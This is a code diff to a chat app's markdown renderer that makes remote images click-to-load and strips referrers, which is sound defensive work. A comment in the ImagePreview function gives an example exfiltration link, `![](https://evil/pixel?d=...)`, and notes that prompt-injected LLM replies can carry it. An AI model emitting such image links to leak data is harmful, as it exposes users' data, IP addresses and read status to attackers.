@@ -5,7 +5,7 @@ import { CHAT_WIDGET_TAG_NAMES } from '../utils/chat-content';
 
 export { hideIncompleteStreamingWidgets } from '../utils/chat-content';
 
-import { isSafeUrl, resolveImageUrl } from './MarkdownContent.url-helpers';
+import { isRemoteImageUrl, isSafeUrl, resolveImageUrl } from './MarkdownContent.url-helpers';
 
 import {
   isRecord,
@@ -21,15 +21,43 @@ import {
 // ImagePreview — inline thumbnail with lightbox expand
 // =============================================================================
 
+function remoteImageHost(src: string): string {
+  try {
+    return new URL(src, 'https://ownpilot.local').host;
+  } catch {
+    return src;
+  }
+}
+
 function ImagePreview({ src, alt }: { src: string; alt: string }) {
   const [error, setError] = useState(false);
   const [expanded, setExpanded] = useState(false);
+  // Remote images are click-to-load. Markdown here is often attacker-controlled
+  // (inbound channel messages, prompt-injected LLM replies), and auto-fetching
+  // `![](https://evil/pixel?d=...)` is a read receipt, an IP leak and a data
+  // exfiltration channel. App-produced images (workspace paths, data:, blob:)
+  // are not remote and still load immediately.
+  const [remoteAllowed, setRemoteAllowed] = useState(false);
 
   if (error) {
     return (
       <span className="inline-flex items-center gap-1 px-2 py-1 text-xs bg-bg-tertiary dark:bg-dark-bg-tertiary rounded text-text-muted dark:text-dark-text-muted">
         [Image: {alt || src}]
       </span>
+    );
+  }
+
+  if (!remoteAllowed && isRemoteImageUrl(src)) {
+    const host = remoteImageHost(src);
+    return (
+      <button
+        type="button"
+        onClick={() => setRemoteAllowed(true)}
+        title={`Load remote image from ${src}`}
+        className="inline-flex items-center gap-1 px-2 py-1 text-xs bg-bg-tertiary dark:bg-dark-bg-tertiary rounded text-text-muted dark:text-dark-text-muted hover:text-primary"
+      >
+        [Image: {alt || host}] Load from {host}
+      </button>
     );
   }
 
@@ -42,13 +70,19 @@ function ImagePreview({ src, alt }: { src: string; alt: string }) {
         onError={() => setError(true)}
         className="inline-block max-w-sm max-h-64 rounded-lg border border-border dark:border-dark-border my-2 cursor-pointer hover:opacity-90 transition-opacity"
         loading="lazy"
+        referrerPolicy="no-referrer"
       />
       {expanded && (
         <div
           className="fixed inset-0 z-50 flex items-center justify-center bg-black/60 cursor-pointer"
           onClick={() => setExpanded(false)}
         >
-          <img src={src} alt={alt} className="max-w-[90vw] max-h-[90vh] rounded-lg shadow-2xl" />
+          <img
+            src={src}
+            alt={alt}
+            className="max-w-[90vw] max-h-[90vh] rounded-lg shadow-2xl"
+            referrerPolicy="no-referrer"
+          />
         </div>
       )}
     </>
